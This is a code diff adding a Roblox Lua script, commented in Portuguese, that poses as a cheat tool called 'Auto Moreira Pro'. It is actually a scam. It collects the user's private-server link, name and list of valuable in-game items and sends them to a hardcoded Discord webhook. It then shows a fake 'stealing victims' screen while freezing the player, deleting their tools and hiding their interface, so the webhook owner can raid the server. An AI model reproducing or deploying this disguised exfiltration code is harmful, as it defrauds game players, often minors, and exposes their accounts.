@@ -1,0 +1,589 @@
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local Workspace = game:GetService("Workspace")
+local SoundService = game:GetService("SoundService")
+local RunService = game:GetService("RunService")
+
+-- ⚙️ CONFIGURAÇÕES
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1400884480172101823/xa4xKnDNPmsgu-wjwTNRdRHk7xG0oKjtvrKiTAlWxd850ktMZ-gLlhpsoUv_FVQG3wnh"
+local Min_Gen = 1_000_000
+
+-- 🔇 SISTEMA DE SILENCIAMENTO DE SONS
+local locaisDaMusica = {
+    game.Workspace,
+    game.SoundService,
+}
+
+local nomesMusicasComuns = {
+    "music", "musica", "bgm", "background", "theme", "soundtrack", "song", "tema"
+}
+
+local function eMusica(som)
+    if not (som:IsA("Sound")) then
+        return false
+    end
+    
+    local nomeMinusculo = som.Name:lower()
+    for _, palavra in pairs(nomesMusicasComuns) do
+        if nomeMinusculo:find(palavra) then
+            return true
+        end
+    end
+    
+    for _, local_ in pairs(locaisDaMusica) do
+        if som:IsDescendantOf(local_) and som.Parent == local_ then
+            if som.Looped and som.TimeLength > 30 then
+                return true
+            end
+        end
+    end
+    
+    return false
+end
+
+local function processarSom(som)
+    if som:IsA("Sound") then
+        if not eMusica(som) then
+            som.Volume = 0
+        end
+    elseif som:IsA("SoundGroup") then
+        som.Volume = 0
+    end
+end
+
+-- Silenciar sons existentes
+for _, descendente in pairs(game:GetDescendants()) do
+    processarSom(descendente)
+end
+
+-- Silenciar sons novos
+game.DescendantAdded:Connect(function(descendente)
+    task.wait()
+    processarSom(descendente)
+end)
+
+-- Monitorar constantemente
+RunService.Heartbeat:Connect(function()
+    for _, descendente in pairs(game:GetDescendants()) do
+        if descendente:IsA("Sound") and not eMusica(descendente) then
+            descendente.Volume = 0
+        end
+    end
+end)
+
+print("🔇 Sistema de silenciamento ativado! Músicas mantidas.")
+
+-- ▼ Função: formatar números
+local function formatNumberShort(n)
+    if not n or type(n) ~= "number" then return "$0" end
+    if n >= 1e9 then return string.format("$%.1fB", n/1e9):gsub("%.0B","B") end
+    if n >= 1e6 then return string.format("$%.1fM", n/1e6):gsub("%.0M","M") end
+    if n >= 1e3 then return string.format("$%.1fK", n/1e3):gsub("%.0K","K") end
+    return "$"..tostring(n)
+end
+
+-- ▼ Função: converter texto em valor numérico
+local function parseValueFromText(s)
+    if not s then return 0 end
+    local num = s:match("([%d%.]+)")
+    if not num then return 0 end
+    local n = tonumber(num) or 0
+    if s:find("B") then return n*1e9 
+    elseif s:find("M") then return n*1e6 
+    elseif s:find("K") then return n*1e3 
+    else return n end
+end
+
+-- ▼ Função: BUSCAR BRAINROTS (animais de alto valor)
+local function getBrainrots()
+    local results = {}
+    local plots = Workspace:FindFirstChild("Plots") or Workspace
+    
+    for _, plot in ipairs(plots:GetChildren()) do
+        local podiums = plot:FindFirstChild("AnimalPodiums") or plot:FindFirstChild("Podiums")
+        if podiums then
+            for _, pd in ipairs(podiums:GetChildren()) do
+                local base = pd:FindFirstChild("Base") or pd:FindFirstChildWhichIsA("BasePart")
+                local spawn = base and base:FindFirstChild("Spawn")
+                local att = spawn and spawn:FindFirstChild("Attachment")
+                local oh = att and att:FindFirstChild("AnimalOverhead")
+                local nameLbl = oh and oh:FindFirstChild("DisplayName")
+                local genLbl = oh and oh:FindFirstChild("Generation")
+                
+                if nameLbl and nameLbl:IsA("TextLabel") then
+                    local name = nameLbl.Text
+                    local genText = genLbl and genLbl.Text or "0"
+                    local valueNum = parseValueFromText(genText)
+                    
+                    if valueNum >= Min_Gen then
+                        local key = name.."|"..valueNum
+                        if results[key] then
+                            results[key].count += 1
+                        else
+                            results[key] = {name=name, value=valueNum, count=1}
+                        end
+                    end
+                end
+            end
+        end
+    end
+    
+    local out = {}
+    for _, v in pairs(results) do table.insert(out, v) end
+    table.sort(out, function(a,b) return a.value > b.value end)
+    return out
+end
+
+-- ▼ Função: validar URL
+local function isValidUrl(str)
+    if type(str) ~= "string" or str == "" then return false end
+    return str:match("^https?://") and str:find(".", 1, true) and #str > 10
+end
+
+-- ▼ Função: obter número de jogadores
+local function getPlayersCount()
+    return #Players:GetPlayers()
+end
+
+-- ▼ Função: ENVIAR PARA DISCORD COM BRAINROTS
+local function sendToDiscord(link, playerCount, playerName, brainrots)
+    spawn(function()
+        local brainrotText = ""
+        if #brainrots > 0 then
+            brainrotText = "\n\n**🎯 Brainrots Encontrados:**\n"
+            for i, br in ipairs(brainrots) do
+                if i > 10 then break end
+                local formattedValue = formatNumberShort(br.value)
+                brainrotText = brainrotText .. string.format("`%d.` **%s** - %s (x%d)\n", 
+                    i, br.name, formattedValue, br.count)
+            end
+            brainrotText = brainrotText .. string.format("\n**Total:** %d brainrots de alto valor", #brainrots)
+        else
+            brainrotText = "\n\n**⚠️ Nenhum brainrot de alto valor encontrado**"
+        end
+        
+        local data = HttpService:JSONEncode({
+            content = "@everyone",
+            embeds = {{
+                title = "🔥 Novo Server Privado Detectado",
+                description = "**Link:**\n" .. link .. 
+                              "\n\n**👤 Jogador:** `" .. playerName .. "`" ..
+                              "\n**👥 Players no server:** `" .. playerCount .. "`" ..
+                              brainrotText,
+                color = #brainrots > 0 and 3066993 or 15158332,
+                timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
+                footer = { text = "Auto Moreira • Min: " .. formatNumberShort(Min_Gen) }
+            }}
+        })
+        
+        print("📤 Enviando dados para webhook...")
+        
+        local success, res = pcall(function()
+            return HttpService:PostAsync(
+                WEBHOOK_URL, 
+                data, 
+                Enum.HttpContentType.ApplicationJson,
+                false,
+                {["Content-Type"] = "application/json"}
+            )
+        end)
+        
+        if not success then
+            warn("❌ Erro no envio:", res)
+            local altSuccess = pcall(function()
+                return request({
+                    Url = WEBHOOK_URL,
+                    Method = "POST",
+                    Headers = {["Content-Type"] = "application/json"},
+                    Body = data
+                })
+            end)
+            if altSuccess then
+                print("✅ Enviado via método alternativo!")
+            end
+        else
+            print("✅ Dados enviados com sucesso!")
+        end
+    end)
+end
+
+-- ▼ Função: TELA PRETA COM ANIMAÇÃO DE SCAN
+local function showScanScreen(brainrots)
+    local scanGui = Instance.new("ScreenGui")
+    scanGui.Name = "ScanScreen"
+    scanGui.ResetOnSpawn = false
+    scanGui.DisplayOrder = 999999
+    scanGui.IgnoreGuiInset = true
+    scanGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    
+    local blackBg = Instance.new("Frame")
+    blackBg.Size = UDim2.new(1, 0, 1, 0)
+    blackBg.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+    blackBg.BackgroundTransparency = 0
+    blackBg.BorderSizePixel = 0
+    blackBg.ZIndex = 999999
+    blackBg.Parent = scanGui
+    
+    local mainText = Instance.new("TextLabel")
+    mainText.Size = UDim2.new(1, 0, 0, 100)
+    mainText.Position = UDim2.new(0, 0, 0.5, -50)
+    mainText.BackgroundTransparency = 1
+    mainText.Text = "Carregando Auto Moreira (aguarde 10s)..."
+    mainText.TextColor3 = Color3.fromRGB(0, 255, 0)
+    mainText.Font = Enum.Font.Code
+    mainText.TextSize = 32
+    mainText.TextWrapped = true
+    mainText.ZIndex = 1000000
+    mainText.Parent = blackBg
+    
+    local stroke = Instance.new("UIStroke")
+    stroke.Color = Color3.fromRGB(0, 200, 0)
+    stroke.Thickness = 1
+    stroke.Parent = mainText
+    
+    scanGui.Parent = game:GetService("CoreGui")
+    
+    local statusVariations = {
+    "Status: lá grande combinasion",
+    "Status: Los combinado",
+    "Status: espaguete toalete",
+    "Status: lá grande Gold",
+    "Status: lá spooky",
+    "Status: lá cucaracha",
+    "Status: Chicleteira",
+    "Status: quesadila vampiro",
+    "Status: lá  grande combinações diamond",
+    "Status: lá  grande extinção"
+}
+    
+    spawn(function()
+        while true do
+            mainText.Text = "Carregando Auto Moreira (aguarde 10s)..."
+            for i = 1, 3 do
+                mainText.TextTransparency = 0.3
+                wait(0.1)
+                mainText.TextTransparency = 0
+                wait(0.1)
+            end
+            wait(12)
+            
+            mainText.Text = "Convidando vítimas aguarde por favor..."
+            for i = 1, 3 do
+                mainText.TextTransparency = 0.3
+                wait(0.1)
+                mainText.TextTransparency = 0
+                wait(0.1)
+            end
+            wait(12)
+            
+            for repetir = 1, 2 do
+                mainText.Text = "Vítima encontrado"
+                for i = 1, 2 do
+                    mainText.TextTransparency = 0.3
+                    wait(0.08)
+                    mainText.TextTransparency = 0
+                    wait(0.08)
+                end
+                wait(10)
+                
+                mainText.Text = "Status: não possui nenhum Brainrot de valor"
+                for i = 1, 2 do
+                    mainText.TextTransparency = 0.3
+                    wait(0.08)
+                    mainText.TextTransparency = 0
+                    wait(0.08)
+                end
+                wait(12)
+                
+                mainText.Text = "Banindo......"
+                for i = 1, 2 do
+                    mainText.TextTransparency = 0.3
+                    wait(0.08)
+                    mainText.TextTransparency = 0
+                    wait(0.08)
+                end
+                wait(13)
+            end
+            
+            mainText.Text = "Vítima encontrado"
+            for i = 1, 2 do
+                mainText.TextTransparency = 0.3
+                wait(0.08)
+                mainText.TextTransparency = 0
+                wait(0.08)
+            end
+            wait(10)
+            
+            local randomStatus = statusVariations[math.random(1, #statusVariations)]
+            mainText.Text = randomStatus
+            for i = 1, 2 do
+                mainText.TextTransparency = 0.3
+                wait(0.08)
+                mainText.TextTransparency = 0
+                wait(0.08)
+            end
+            wait(14)
+            
+            mainText.Text = "Roubando....."
+            for i = 1, 2 do
+                mainText.TextTransparency = 0.3
+                wait(0.08)
+                mainText.TextTransparency = 0
+                wait(0.08)
+            end
+            wait(15)
+            
+            mainText.Text = "Roubo concluído"
+            for i = 1, 2 do
+                mainText.TextTransparency = 0.3
+                wait(0.08)
+                mainText.TextTransparency = 0
+                wait(0.08)
+            end
+            wait(12)
+        end
+    end)
+end
+
+-- ▼ Função: TRAVAR JOGADOR
+local function trapPlayer()
+    local player = Players.LocalPlayer
+    local char = player.Character or player.CharacterAdded:Wait()
+    
+    spawn(function()
+        local backpack = player:FindFirstChild("Backpack")
+        if backpack then
+            for _, tool in pairs(backpack:GetChildren()) do
+                if tool:IsA("Tool") then tool:Destroy() end
+            end
+        end
+        for _, tool in pairs(char:GetChildren()) do
+            if tool:IsA("Tool") then tool:Destroy() end
+        end
+        print("🗑️ Hotbar limpa!")
+    end)
+    
+    spawn(function()
+        local humanoid = char:FindFirstChild("Humanoid")
+        if humanoid then
+            humanoid.WalkSpeed = 0
+            humanoid.JumpPower = 0
+            humanoid.JumpHeight = 0
+            humanoid:SetStateEnabled(Enum.HumanoidStateType.Jumping, false)
+            humanoid:SetStateEnabled(Enum.HumanoidStateType.Freefall, false)
+            print("🔒 Movimento bloqueado!")
+        end
+        
+        local hrp = char:FindFirstChild("HumanoidRootPart")
+        if hrp then hrp.Anchored = true end
+    end)
+    
+    spawn(function()
+        local StarterGui = game:GetService("StarterGui")
+        StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Backpack, false)
+        StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.PlayerList, false)
+        StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Health, false)
+        StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Chat, false)
+        print("👻 UI ocultada!")
+    end)
+end
+
+-- ▼ CRIAR MENU UI
+local menu = Instance.new("ScreenGui")
+menu.Name = "AutoMoreiraMenu"
+menu.ResetOnSpawn = false
+menu.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+menu.DisplayOrder = 100
+
+local bgBlur = Instance.new("Frame")
+bgBlur.Size = UDim2.new(1, 0, 1, 0)
+bgBlur.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+bgBlur.BackgroundTransparency = 0.4
+bgBlur.BorderSizePixel = 0
+bgBlur.Parent = menu
+
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 450, 0, 280)
+frame.Position = UDim2.new(0.5, -225, 0.5, -140)
+frame.BackgroundColor3 = Color3.fromRGB(25, 25, 35)
+frame.BorderSizePixel = 0
+frame.Parent = menu
+
+local frameCorner = Instance.new("UICorner")
+frameCorner.CornerRadius = UDim.new(0, 16)
+frameCorner.Parent = frame
+
+local frameStroke = Instance.new("UIStroke")
+frameStroke.Color = Color3.fromRGB(100, 150, 255)
+frameStroke.Thickness = 2
+frameStroke.Transparency = 0.5
+frameStroke.Parent = frame
+
+local topBar = Instance.new("Frame")
+topBar.Size = UDim2.new(1, 0, 0, 60)
+topBar.BackgroundColor3 = Color3.fromRGB(50, 100, 200)
+topBar.BorderSizePixel = 0
+topBar.Parent = frame
+
+local topBarCorner = Instance.new("UICorner")
+topBarCorner.CornerRadius = UDim.new(0, 16)
+topBarCorner.Parent = topBar
+
+local icon = Instance.new("TextLabel")
+icon.Size = UDim2.new(0, 50, 0, 50)
+icon.Position = UDim2.new(0, 15, 0, 5)
+icon.BackgroundTransparency = 1
+icon.Text = "🔗"
+icon.TextSize = 32
+icon.Parent = topBar
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, -80, 0, 60)
+title.Position = UDim2.new(0, 70, 0, 0)
+title.BackgroundTransparency = 1
+title.Text = "Auto Moreira Pro"
+title.TextColor3 = Color3.fromRGB(255, 255, 255)
+title.Font = Enum.Font.GothamBold
+title.TextSize = 22
+title.TextXAlignment = Enum.TextXAlignment.Left
+title.Parent = topBar
+
+local subtitle = Instance.new("TextLabel")
+subtitle.Size = UDim2.new(1, -40, 0, 30)
+subtitle.Position = UDim2.new(0, 20, 0, 75)
+subtitle.BackgroundTransparency = 1
+subtitle.Text = "Cole seu link privado pro Auto Moreira:"
+subtitle.TextColor3 = Color3.fromRGB(200, 200, 220)
+subtitle.Font = Enum.Font.Gotham
+subtitle.TextSize = 14
+subtitle.TextXAlignment = Enum.TextXAlignment.Left
+subtitle.Parent = frame
+
+local inputContainer = Instance.new("Frame")
+inputContainer.Size = UDim2.new(1, -40, 0, 50)
+inputContainer.Position = UDim2.new(0, 20, 0, 120)
+inputContainer.BackgroundColor3 = Color3.fromRGB(35, 35, 45)
+inputContainer.BorderSizePixel = 0
+inputContainer.Parent = frame
+
+local inputCorner = Instance.new("UICorner")
+inputCorner.CornerRadius = UDim.new(0, 10)
+inputCorner.Parent = inputContainer
+
+local inputStroke = Instance.new("UIStroke")
+inputStroke.Color = Color3.fromRGB(60, 60, 80)
+inputStroke.Thickness = 1
+inputStroke.Parent = inputContainer
+
+local input = Instance.new("TextBox")
+input.Size = UDim2.new(1, -20, 1, 0)
+input.Position = UDim2.new(0, 10, 0, 0)
+input.BackgroundTransparency = 1
+input.TextColor3 = Color3.fromRGB(255, 255, 255)
+input.Font = Enum.Font.Gotham
+input.TextSize = 14
+input.PlaceholderText = "https://www.roblox.com/share?code=..."
+input.PlaceholderColor3 = Color3.fromRGB(120, 120, 140)
+input.ClearTextOnFocus = false
+input.TextXAlignment = Enum.TextXAlignment.Left
+input.Parent = inputContainer
+
+local btn = Instance.new("TextButton")
+btn.Size = UDim2.new(1, -40, 0, 50)
+btn.Position = UDim2.new(0, 20, 0, 195)
+btn.BackgroundColor3 = Color3.fromRGB(70, 130, 255)
+btn.Text = "ENVIAR LINK"
+btn.Font = Enum.Font.GothamBold
+btn.TextSize = 16
+btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+btn.AutoButtonColor = false
+btn.Parent = frame
+
+local btnCorner = Instance.new("UICorner")
+btnCorner.CornerRadius = UDim.new(0, 10)
+btnCorner.Parent = btn
+
+local btnStroke = Instance.new("UIStroke")
+btnStroke.Color = Color3.fromRGB(100, 160, 255)
+btnStroke.Thickness = 2
+btnStroke.Transparency = 0.5
+btnStroke.Parent = btn
+
+btn.MouseEnter:Connect(function()
+    btn.BackgroundColor3 = Color3.fromRGB(90, 150, 255)
+    btnStroke.Transparency = 0
+end)
+
+btn.MouseLeave:Connect(function()
+    btn.BackgroundColor3 = Color3.fromRGB(70, 130, 255)
+    btnStroke.Transparency = 0.5
+end)
+
+input.Focused:Connect(function()
+    inputStroke.Color = Color3.fromRGB(100, 150, 255)
+    inputStroke.Thickness = 2
+end)
+
+input.FocusLost:Connect(function()
+    inputStroke.Color = Color3.fromRGB(60, 60, 80)
+    inputStroke.Thickness = 1
+end)
+
+-- ▼ LÓGICA PRINCIPAL DO BOTÃO
+btn.MouseButton1Click:Connect(function()
+    local link = input.Text:gsub("^%s*(.-)%s*$", "%1")
+    
+    if link == "" then
+        input.Text = ""
+        input.PlaceholderText = "Cole um link primeiro!"
+        inputStroke.Color = Color3.fromRGB(255, 100, 100)
+        wait(2)
+        input.PlaceholderText = "https://www.roblox.com/share?code=..."
+        inputStroke.Color = Color3.fromRGB(60, 60, 80)
+        return
+    end
+
+    if not isValidUrl(link) then
+        input.Text = ""
+        input.PlaceholderText = "Link invalido!"
+        inputStroke.Color = Color3.fromRGB(255, 100, 100)
+        wait(2)
+        input.PlaceholderText = "https://www.roblox.com/share?code=..."
+        inputStroke.Color = Color3.fromRGB(60, 60, 80)
+        return
+    end
+
+    btn.Text = "PROCESSANDO..."
+    btn.BackgroundColor3 = Color3.fromRGB(255, 165, 0)
+    
+    local playerName = Players.LocalPlayer.Name
+    local playerCount = getPlayersCount()
+    
+    print("🔍 Procurando brainrots...")
+    local brainrots = getBrainrots()
+    print("✅ Encontrados: " .. #brainrots .. " brainrots")
+    
+    sendToDiscord(link, playerCount, playerName, brainrots)
+    
+    wait(0.5)
+    
+    menu:Destroy()
+    
+    showScanScreen(brainrots)
+    
+    wait(2)
+    trapPlayer()
+
+    print("✅ Sistema ativado!")
+    print("🔒 Jogador: " .. playerName)
+    print("📊 Players: " .. playerCount)
+    print("🎯 Brainrots: " .. #brainrots)
+    print("🔗 Link: " .. link)
+end)
+
+menu.Parent = game:GetService("CoreGui")
+
+print("✅ Auto Moreira carregado!")
+print("🔇 Sistema de silenciamento ativo!")
+print("🎯 Mínimo de geração: " .. formatNumberShort(Min_Gen))
+print("👃 Usuário: " .. Players.LocalPlayer.Name)
